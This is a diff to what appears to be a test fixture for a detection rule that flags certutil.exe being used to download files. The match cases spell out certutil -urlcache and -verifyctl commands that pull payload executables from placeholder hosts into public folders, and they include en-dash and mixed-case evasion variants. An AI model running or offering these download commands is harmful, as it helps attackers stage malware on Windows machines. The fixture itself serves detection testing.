@@ -1,10 +1,14 @@
 match:
-  - Image: 'C:\Windows\System32\certutil.exe'
-    CommandLine: 'certutil.exe -urlcache -split -f http://203.0.113.10/payload.exe C:\Users\Public\p.exe'
-  - Image: 'C:\Windows\System32\certutil.exe'
-    CommandLine: 'certutil /verifyctl /f https://example.net/a.txt out.txt'
+- Image: C:\Windows\System32\certutil.exe
+  CommandLine: certutil.exe -urlcache -split -f http://203.0.113.10/payload.exe C:\Users\Public\p.exe
+- Image: C:\Windows\System32\certutil.exe
+  CommandLine: certutil /verifyctl /f https://example.net/a.txt out.txt
+- Image: C:\Windows\System32\certutil.exe
+  CommandLine: certutil –urlcache -f http://203.0.113.1/a a.exe
+- Image: C:\Windows\System32\certutil.exe
+  CommandLine: certutil -URLCache -split -f HTTP://203.0.113.1/a a
 nomatch:
-  - Image: 'C:\Windows\System32\certutil.exe'
-    CommandLine: 'certutil -hashfile C:\Tools\setup.exe SHA256'
-  - Image: 'C:\Windows\System32\certutil.exe'
-    CommandLine: 'certutil -urlcache *'
+- Image: C:\Windows\System32\certutil.exe
+  CommandLine: certutil -hashfile C:\Tools\setup.exe SHA256
+- Image: C:\Windows\System32\certutil.exe
+  CommandLine: certutil -urlcache *
